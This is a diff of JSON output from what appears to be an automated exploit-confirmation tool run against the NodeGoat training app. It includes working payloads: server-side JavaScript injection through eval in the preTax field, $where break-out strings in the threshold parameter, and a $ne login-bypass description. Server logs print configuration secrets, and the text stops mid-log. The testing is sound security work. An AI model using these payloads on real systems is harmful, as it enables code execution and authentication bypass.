@@ -64,6 +64,48 @@
     },
     {
       "path": {
+        "id": "POST /login:app/data/user-dao.js:91:0",
+        "file": "app/routes/session.js",
+        "route": "/login",
+        "method": "POST",
+        "handler_line": 53,
+        "sources": [
+          {
+            "expr": "req.body",
+            "line": 57
+          }
+        ],
+        "sink": {
+          "kind": "nosql",
+          "call": "usersCol.findOne",
+          "line": 91,
+          "dynamic": true,
+          "file": "app/data/user-dao.js",
+          "tainted": true,
+          "trace": "req.body (app/routes/session.js:57) -> userName (app/routes/session.js:54) -> userName (app/routes/session.js:58)"
+        },
+        "route_file": "app/routes/index.js",
+        "via": "userDAO.validateLogin",
+        "confidence": "low",
+        "condition": "",
+        "guards": [],
+        "unresolved": [],
+        "lang": "js",
+        "lines": [
+          91
+        ],
+        "snippet": null
+      },
+      "exploitable": true,
+      "vuln_type": "nosql_injection",
+      "score": 9,
+      "parsed": true,
+      "inferred": false,
+      "reason": "req.body.userName passed unsanitized into findOne query object, allowing $ne/$gt operator injection to bypass auth.",
+      "retried": false
+    },
+    {
+      "path": {
         "id": "GET /allocations/:userId:app/data/allocations-dao.js:78:0",
         "file": "app/routes/allocations.js",
         "route": "/allocations/:userId",
@@ -101,11 +143,11 @@
         "snippet": null
       },
       "exploitable": true,
-      "vuln_type": "NoSQL injection ($where)",
+      "vuln_type": "nosql_injection",
       "score": 9,
       "parsed": true,
       "inferred": false,
-      "reason": "threshold from request is interpolated unsanitized into $where JS string, enabling arbitrary code execution.",
+      "reason": "req.query threshold is interpolated unsanitized into $where JS expression; the sanitizing fix is commented out, enabling arbitrary JS execution.",
       "retried": false
     },
     {
@@ -151,49 +193,7 @@
       "score": 9,
       "parsed": true,
       "inferred": false,
-      "reason": "req.query.threshold interpolated unsanitized into $where JS expression, enabling arbitrary JS execution in MongoDB query.",
-      "retried": false
-    },
-    {
-      "path": {
-        "id": "POST /login:app/data/user-dao.js:91:0",
-        "file": "app/routes/session.js",
-        "route": "/login",
-        "method": "POST",
-        "handler_line": 53,
-        "sources": [
-          {
-            "expr": "req.body",
-            "line": 57
-          }
-        ],
-        "sink": {
-          "kind": "nosql",
-          "call": "usersCol.findOne",
-          "line": 91,
-          "dynamic": true,
-          "file": "app/data/user-dao.js",
-          "tainted": true,
-          "trace": "req.body (app/routes/session.js:57) -> userName (app/routes/session.js:54) -> userName (app/routes/session.js:58)"
-        },
-        "route_file": "app/routes/index.js",
-        "via": "userDAO.validateLogin",
-        "confidence": "low",
-        "condition": "",
-        "guards": [],
-        "unresolved": [],
-        "lang": "js",
-        "lines": [
-          91
-        ],
-        "snippet": null
-      },
-      "exploitable": true,
-      "vuln_type": "NoSQL injection",
-      "score": 8,
-      "parsed": true,
-      "inferred": false,
-      "reason": "req.body userName passed directly as findOne query value; object payloads like {$ne:null} enable auth bypass.",
+      "reason": "req.query.threshold is interpolated unsanitized into a $where JavaScript expression, enabling arbitrary JS execution in MongoDB.",
       "retried": false
     },
     {
@@ -235,7 +235,7 @@
       "score": 8,
       "parsed": true,
       "inferred": false,
-      "reason": "req.body.userName passed unsanitized into findOne query object; object payload like {$ne:null} can bypass auth.",
+      "reason": "req.body.userName passed unsanitized into findOne query object; nested operator objects like $ne can bypass auth.",
       "retried": false
     },
     {
@@ -285,53 +285,11 @@
         "snippet": null
       },
       "exploitable": false,
-      "vuln_type": "nosql",
+      "vuln_type": "nosql_injection",
       "score": 2,
       "parsed": true,
       "inferred": false,
-      "reason": "Query uses userId, not req.body; update doc keys are fixed fields with scalar values, no operator injection.",
-      "retried": false
-    },
-    {
-      "path": {
-        "id": "POST /benefits:app/data/benefits-dao.js:24:0",
-        "file": "app/routes/benefits.js",
-        "route": "/benefits",
-        "method": "POST",
-        "handler_line": 29,
-        "sources": [
-          {
-            "expr": "req.body",
-            "line": 33
-          }
-        ],
-        "sink": {
-          "kind": "nosql",
-          "call": "usersCol.update",
-          "line": 24,
-          "dynamic": false,
-          "file": "app/data/benefits-dao.js",
-          "tainted": true,
-          "trace": "req.body (app/routes/benefits.js:33) -> userId (app/routes/benefits.js:30) -> userId (app/routes/benefits.js:35)"
-        },
-        "route_file": "app/routes/index.js",
-        "via": "benefitsDAO.updateBenefits",
-        "confidence": "low",
-        "condition": "",
-        "guards": [],
-        "unresolved": [],
-        "lang": "js",
-        "lines": [
-          24
-        ],
-        "snippet": null
-      },
-      "exploitable": false,
-      "vuln_type": "nosql",
-      "score": 2,
-      "parsed": true,
-      "inferred": false,
-      "reason": "Query filter uses parseInt(userId), preventing operator injection; startDate only sets a field value.",
+      "reason": "Body fields are stored as document values, not query selectors; query uses userId, not req.body.",
       "retried": false
     },
     {
@@ -373,7 +331,7 @@
       "score": 1,
       "parsed": true,
       "inferred": false,
-      "reason": "Insert builds a fixed-shape document from scalar fields; no raw req.body object reaches the query, so no operator injection.",
+      "reason": "insert stores a fixed-shape document of plain string fields; no query operators or dynamic keys, so no NoSQL injection.",
       "retried": false
     },
     {
@@ -415,7 +373,7 @@
       "score": 1,
       "parsed": true,
       "inferred": false,
-      "reason": "Query uses parseInt'd _id and $set with plain scalar values; no operator injection from req.body.",
+      "reason": "Fields are assigned as literal values under $set; _id is parseInt'd, so no operator injection reaches users.update.",
       "retried": false
     },
     {
@@ -469,7 +427,49 @@
       "score": 1,
       "parsed": true,
       "inferred": false,
-      "reason": "findOne uses parseInt(userId) scalar; req.body values only reach contribution fields, not the query object.",
+      "reason": "findOne uses parseInt(userId) producing a number, not an attacker-controlled object; no NoSQL operator injection possible.",
+      "retried": false
+    },
+    {
+      "path": {
+        "id": "POST /benefits:app/data/benefits-dao.js:24:0",
+        "file": "app/routes/benefits.js",
+        "route": "/benefits",
+        "method": "POST",
+        "handler_line": 29,
+        "sources": [
+          {
+            "expr": "req.body",
+            "line": 33
+          }
+        ],
+        "sink": {
+          "kind": "nosql",
+          "call": "usersCol.update",
+          "line": 24,
+          "dynamic": false,
+          "file": "app/data/benefits-dao.js",
+          "tainted": true,
+          "trace": "req.body (app/routes/benefits.js:33) -> userId (app/routes/benefits.js:30) -> userId (app/routes/benefits.js:35)"
+        },
+        "route_file": "app/routes/index.js",
+        "via": "benefitsDAO.updateBenefits",
+        "confidence": "low",
+        "condition": "",
+        "guards": [],
+        "unresolved": [],
+        "lang": "js",
+        "lines": [
+          24
+        ],
+        "snippet": null
+      },
+      "exploitable": false,
+      "vuln_type": "nosql_injection",
+      "score": 1,
+      "parsed": true,
+      "inferred": false,
+      "reason": "userId is parseInt-coerced to a number, preventing operator injection; startDate is only a $set value, not a query operator.",
       "retried": false
     },
     {
@@ -515,7 +515,7 @@
       "score": 1,
       "parsed": true,
       "inferred": false,
-      "reason": "userId is parseInt-converted to integer before findOne; no object injection possible and input doesn't reach it.",
+      "reason": "userId is parseInt-cast before findOne; no object injection possible and input does not reach the call unsanitized.",
       "retried": false
     },
     {
@@ -561,7 +561,7 @@
       "score": 1,
       "parsed": true,
       "inferred": false,
-      "reason": "insert stores user value as a document field; no query operators interpreted, so no NoSQL injection.",
+      "reason": "insert stores req.body.memo as a document field value; no query operators or filters are constructed, so no injection occurs.",
       "retried": false
     },
     {
@@ -603,11 +603,11 @@
       "score": 0,
       "parsed": true,
       "inferred": false,
-      "reason": "Query is a static constant object; req.body never reaches usersCol.find.",
+      "reason": "Query is a static constant; req.body never reaches usersCol.find, so no injection is possible.",
       "retried": false
     }
   ],
-  "run_dir": "/Users/mac/Desktop/kha1ide/projects/good-work-projects/hackathons/fireworks-Ultrafast-hackathon/proofpatch/runs/20261218-043207-6fa9",
+  "run_dir": "/Users/mac/Desktop/kha1ide/projects/good-work-projects/hackathons/fireworks-Ultrafast-hackathon/proofpatch/runs/20261218-053059-17ba",
   "stack": {
     "apps": [
       {
@@ -656,7 +656,7 @@
                   "path": "/contributions",
                   "headers": {},
                   "body": {
-                    "preTax": "res.end('pp' + (7*191)); throw new Error('x')",
+                    "preTax": "res.end('pp'+(7*191))",
                     "afterTax": "0",
                     "roth": "0"
                   },
@@ -664,11 +664,11 @@
                 }
               ],
               "marker": "pp1337",
-              "explanation": "Login as user1, then POST eval payload in preTax. If eval executes, server computes and returns pp1337 before throwing to stop further rendering."
+              "explanation": "Login as user1, then POST /contributions with preTax set to res.end('pp'+(7*191)). eval executes it, writing pp1337 to the response, proving server-side JS injection."
             },
             "problem": null,
             "target_running": true,
-            "logs": "unds\":16,\"bonds\":69}\ncountersCol.insert\n{\"result\":{\"ok\":1,\"n\":1},\"ops\":[{\"_id\":\"userId\",\"seq\":3}],\"insertedCount\":1,\"insertedIds\":[\"userId\"]}\nallocations.insertMany\n{\"result\":{\"ok\":1,\"n\":3},\"ops\":[{\"userId\":1,\"stocks\":12,\"funds\":25,\"bonds\":63,\"_id\":\"6b24a94f8f3d6b0008a9209b\"},{\"userId\":2,\"stocks\":29,\"funds\":27,\"bonds\":44,\"_id\":\"6b24a94f8f3d6b0008a9209c\"},{\"userId\":3,\"stocks\":15,\"funds\":16,\"bonds\":69,\"_id\":\"6b24a94f8f3d6b0008a9209d\"}],\"insertedCount\":3,\"insertedIds\":[\"6b24a94f8f3d6b0008a9209b\",\"6b24a94f8f3d6b0008a9209c\",\"6b24a94f8f3d6b0008a9209d\"]}\nDatabase reset performed successfully\nCurrent Config:\n{\n  port: 4000,\n  db: 'mongodb://mongo:27017/nodegoat',\n  cookieSecret: 'session_cookie_secret_key_here',\n  cryptoKey: 'a_secure_key_for_crypto_here',\n  cryptoAlgo: 'aes256',\n  hostName: 'localhost',\n  environmentalScripts: [\n    `<script>document.write(\"<script src='http://\" + (location.host || \"localhost\").split(\":\")[0] + \":35729/livereload.js'></\" + \"script>\");</script>`\n  ],\n  zapHostName: '192.168.56.20',\n  zapPort: '8080',\n  zapApiKey: 'v9dn0balpqas1pcc281tn5ood1',\n  zapApiFeedbackSpeed: 5000\n}\nConnected to the database\nExpress http server listening on port 4000\nx\nError: x\n    at eval (eval at ContributionsHandler.handleContributionsUpdate (/home/node/app/app/routes/contributions.js:32:24), <anonymous>:1:32)\n    at ContributionsHandler.handleContributionsUpdate (/home/node/app/app/routes/contributions.js:32:24)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at next (/home/node/app/node_modules/express/lib/router/route.js:137:13)\n    at SessionHandler.isLoggedInMiddleware (/home/node/app/app/routes/session.js:38:20)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at next (/home/node/app/node_modules/express/lib/router/route.js:137:13)\n    at Route.dispatch (/home/node/app/node_modules/express/lib/router/route.js:112:3)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at /home/node/app/node_modules/express/lib/router/index.js:281:22\n    at Function.process_params (/home/node/app/node_modules/express/lib/router/index.js:335:12)\n    at next (/home/node/app/node_modules/express/lib/router/index.js:275:10)\n    at serveStatic (/home/node/app/node_modules/serve-static/index.js:75:16)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at trim_prefix (/home/node/app/node_modules/express/lib/router/index.js:317:13)\n    at /home/node/app/node_modules/express/lib/router/index.js:284:7\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\n",
+            "logs": "sertedIds\":[1,2,3]}\nAllocations to insert:\n{\"userId\":1,\"stocks\":12,\"funds\":19,\"bonds\":69}\n{\"userId\":2,\"stocks\":40,\"funds\":30,\"bonds\":30}\n{\"userId\":3,\"stocks\":40,\"funds\":35,\"bonds\":25}\nallocations.insertMany\n{\"result\":{\"ok\":1,\"n\":3},\"ops\":[{\"userId\":1,\"stocks\":12,\"funds\":19,\"bonds\":69,\"_id\":\"6b24b7181e54de0008a53286\"},{\"userId\":2,\"stocks\":40,\"funds\":30,\"bonds\":30,\"_id\":\"6b24b7181e54de0008a53287\"},{\"userId\":3,\"stocks\":40,\"funds\":35,\"bonds\":25,\"_id\":\"6b24b7181e54de0008a53288\"}],\"insertedCount\":3,\"insertedIds\":[\"6b24b7181e54de0008a53286\",\"6b24b7181e54de0008a53287\",\"6b24b7181e54de0008a53288\"]}\nDatabase reset performed successfully\nCurrent Config:\n{\n  port: 4000,\n  db: 'mongodb://mongo:27017/nodegoat',\n  cookieSecret: 'session_cookie_secret_key_here',\n  cryptoKey: 'a_secure_key_for_crypto_here',\n  cryptoAlgo: 'aes256',\n  hostName: 'localhost',\n  environmentalScripts: [\n    `<script>document.write(\"<script src='http://\" + (location.host || \"localhost\").split(\":\")[0] + \":35729/livereload.js'></\" + \"script>\");</script>`\n  ],\n  zapHostName: '192.168.56.20',\n  zapPort: '8080',\n  zapApiKey: 'v9dn0balpqas1pcc281tn5ood1',\n  zapApiFeedbackSpeed: 5000\n}\nConnected to the database\nExpress http server listening on port 4000\nUpdated contributions\nCannot set headers after they are sent to the client\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\n",
             "responses": [
               {
                 "method": "POST",
@@ -718,7 +718,7 @@
               "path": "/contributions",
               "headers": {},
               "body": {
-                "preTax": "res.end('pp' + (7*191)); throw new Error('x')",
+                "preTax": "res.end('pp'+(7*191))",
                 "afterTax": "0",
                 "roth": "0"
               },
@@ -726,12 +726,12 @@
             }
           ],
           "marker": "pp1337",
-          "explanation": "Login as user1, then POST eval payload in preTax. If eval executes, server computes and returns pp1337 before throwing to stop further rendering."
+          "explanation": "Login as user1, then POST /contributions with preTax set to res.end('pp'+(7*191)). eval executes it, writing pp1337 to the response, proving server-side JS injection."
         }
       },
       {
-        "finding_id": "GET /allocations/:userId:app/data/allocations-dao.js:78:0",
-        "vuln_type": "NoSQL injection ($where)",
+        "finding_id": "POST /login:app/data/user-dao.js:91:0",
+        "vuln_type": "nosql_injection",
         "confirmed": false,
         "proof": null,
         "attempts": [
@@ -742,14 +742,25 @@
           },
           {
             "n": 2,
+            "plan": null,
+            "problem": "reply had no steps list"
+          }
+        ]
+      },
+      {
+        "finding_id": "GET /allocations/:userId:app/data/allocations-dao.js:78:0",
+        "vuln_type": "nosql_injection",
+        "confirmed": true,
+        "proof": "marker",
+        "attempts": [
+          {
+            "n": 1,
             "plan": {
               "steps": [
                 {
                   "method": "POST",
                   "path": "/login",
-                  "headers": {
-                    "content-type": "application/x-www-form-urlencoded"
-                  },
+                  "headers": {},
                   "body": {
                     "userName": "user1",
                     "password": "User1_123"
@@ -758,18 +769,18 @@
                 },
                 {
                   "method": "GET",
-                  "path": "/allocations/2?threshold=%27%3B%20throw%20new%20Error%28%27pp%27%20%2B%20%287%2A191%29%29%3B%20%2F%2F",
+                  "path": "/allocations/2?threshold=%27%3B%20throw%20new%20Error%28%27pp%27%20%2B%20%287%2A191%29%29%3B%20return%20true%3B%20%2F%2F",
                   "headers": {},
                   "body": null,
                   "form": false
                 }
               ],
               "marker": "pp1337",
-              "explanation": "Log in as user1, then inject a $where break-out in threshold that throws an error containing pp1337; the error page reveals the computed marker, proving server-side JS execution."
+              "explanation": "Log in as user1, then inject a threshold that closes the $where string and throws an Error containing server-computed pp1337, proving arbitrary JS execution in the NoSQL query."
             },
             "problem": null,
             "target_running": true,
-            "logs": "route.js:112:3)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at /home/node/app/node_modules/express/lib/router/index.js:281:22\n    at Function.process_params (/home/node/app/node_modules/express/lib/router/index.js:335:12)\n    at next (/home/node/app/node_modules/express/lib/router/index.js:275:10)\n    at serveStatic (/home/node/app/node_modules/serve-static/index.js:75:16)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at trim_prefix (/home/node/app/node_modules/express/lib/router/index.js:317:13)\n    at /home/node/app/node_modules/express/lib/router/index.js:284:7\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\nx is not defined\nReferenceError: x is not defined\n    at eval (eval at ContributionsHandler.handleContributionsUpdate (/home/node/app/app/routes/contributions.js:32:24), <anonymous>:1:1)\n    at ContributionsHandler.handleContributionsUpdate (/home/node/app/app/routes/contributions.js:32:24)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at next (/home/node/app/node_modules/express/lib/router/route.js:137:13)\n    at SessionHandler.isLoggedInMiddleware (/home/node/app/app/routes/session.js:38:20)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at next (/home/node/app/node_modules/express/lib/router/route.js:137:13)\n    at Route.dispatch (/home/node/app/node_modules/express/lib/router/route.js:112:3)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at /home/node/app/node_modules/express/lib/router/index.js:281:22\n    at Function.process_params (/home/node/app/node_modules/express/lib/router/index.js:335:12)\n    at next (/home/node/app/node_modules/express/lib/router/index.js:275:10)\n    at serveStatic (/home/node/app/node_modules/serve-static/index.js:75:16)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at trim_prefix (/home/node/app/node_modules/express/lib/router/index.js:317:13)\n    at /home/node/app/node_modules/express/lib/router/index.js:284:7\nSyntaxError: missing } after function body :\n@:1:91\n\nMongoError: SyntaxError: missing } after function body :\n@:1:91\n\n    at Function.MongoError.create (/home/node/app/node_modules/mongodb-core/lib/error.js:31:11)\n    at queryCallback (/home/node/app/node_modules/mongodb-core/lib/cursor.js:212:36)\n    at /home/node/app/node_modules/mongodb-core/lib/connection/pool.js:469:18\n    at processTicksAndRejections (internal/process/task_queues.js:79:11)\n",
+            "logs": "  port: 4000,\n  db: 'mongodb://mongo:27017/nodegoat',\n  cookieSecret: 'session_cookie_secret_key_here',\n  cryptoKey: 'a_secure_key_for_crypto_here',\n  cryptoAlgo: 'aes256',\n  hostName: 'localhost',\n  environmentalScripts: [\n    `<script>document.write(\"<script src='http://\" + (location.host || \"localhost\").split(\":\")[0] + \":35729/livereload.js'></\" + \"script>\");</script>`\n  ],\n  zapHostName: '192.168.56.20',\n  zapPort: '8080',\n  zapApiKey: 'v9dn0balpqas1pcc281tn5ood1',\n  zapApiFeedbackSpeed: 5000\n}\nConnected to the database\nExpress http server listening on port 4000\nUpdated contributions\nCannot set headers after they are sent to the client\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\nSyntaxError: missing } after function body :\n@:1:104\n\nMongoError: SyntaxError: missing } after function body :\n@:1:104\n\n    at Function.MongoError.create (/home/node/app/node_modules/mongodb-core/lib/error.js:31:11)\n    at queryCallback (/home/node/app/node_modules/mongodb-core/lib/cursor.js:212:36)\n    at /home/node/app/node_modules/mongodb-core/lib/connection/pool.js:469:18\n    at processTicksAndRejections (internal/process/task_queues.js:79:11)\n",
             "responses": [
               {
                 "method": "POST",
@@ -780,31 +791,18 @@
               },
               {
                 "method": "GET",
-                "path": "/allocations/2?threshold=%27%3B%20throw%20new%20Error%28%27pp%27%20%2B%20%287%2A191%29%29%3B%20%2F%2F",
+                "path": "/allocations/2?threshold=%27%3B%20throw%20new%20Error%28%27pp%27%20%2B%20%287%2A191%29%29%3B%20return%20true%3B%20%2F%2F",
                 "status": 500,
                 "location": null,
-                "body": "<!doctype HTML>\n<html>\n\n<head>\n    <title>Internal Error</title>\n</head>\n\n<body>\n\n    Oops..\n    <br>MongoError: SyntaxError: missing } after function body :\n@:1:91\n\n</body>\n\n</html>"
+                "body": "<!doctype HTML>\n<html>\n\n<head>\n    <title>Internal Error</title>\n</head>\n\n<body>\n\n    Oops..\n    <br>MongoError: SyntaxError: missing } after function body :\n@:1:104\n\n</body>\n\n</html>"
               }
             ],
             "baseline": [],
             "marker_found_in_steps": [],
             "judge": {
               "confirmed": false,
-              "reason": "Marker pp1337 absent; only a MongoError syntax error returned, so injected JS did not execute to reveal the computed marker."
+              "reason": "Injection caused a JS parse SyntaxError, not the thrown Error with pp1337; marker absent, so no code execution proven."
             }
-          }
-        ]
-      },
-      {
-        "finding_id": "GET /allocations/:userId:app/data/allocations-dao.js:86:1",
-        "vuln_type": "NoSQL injection ($where)",
-        "confirmed": true,
-        "proof": "judged",
-        "attempts": [
-          {
-            "n": 1,
-            "plan": null,
-            "problem": "reply had no steps list"
           },
           {
             "n": 2,
@@ -822,18 +820,18 @@
                 },
                 {
                   "method": "GET",
-                  "path": "/allocations/2?threshold=%27%3B%20throw%20new%20Error%28%27pp%27%2B%287%2A191%29%29%3B%20%2F%2F",
+                  "path": "/allocations/2?threshold=%27%3B%20throw%20new%20Error%28%27pp%27%20%2B%20%287%2A191%29%29%3B%20var%20x%20%3D%20%27",
                   "headers": {},
                   "body": null,
                   "form": false
                 }
               ],
               "marker": "pp1337",
-              "explanation": "Login as user1, then inject JS into threshold to throw a computed error; the error page reveals pp1337 only if $where executes."
+              "explanation": "Injected threshold breaks out of the string and throws an Error containing computed 7*191, which the error handler renders as pp1337."
             },
             "problem": null,
             "target_running": true,
-            "logs": "r.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at trim_prefix (/home/node/app/node_modules/express/lib/router/index.js:317:13)\n    at /home/node/app/node_modules/express/lib/router/index.js:284:7\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\nx is not defined\nReferenceError: x is not defined\n    at eval (eval at ContributionsHandler.handleContributionsUpdate (/home/node/app/app/routes/contributions.js:32:24), <anonymous>:1:1)\n    at ContributionsHandler.handleContributionsUpdate (/home/node/app/app/routes/contributions.js:32:24)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at next 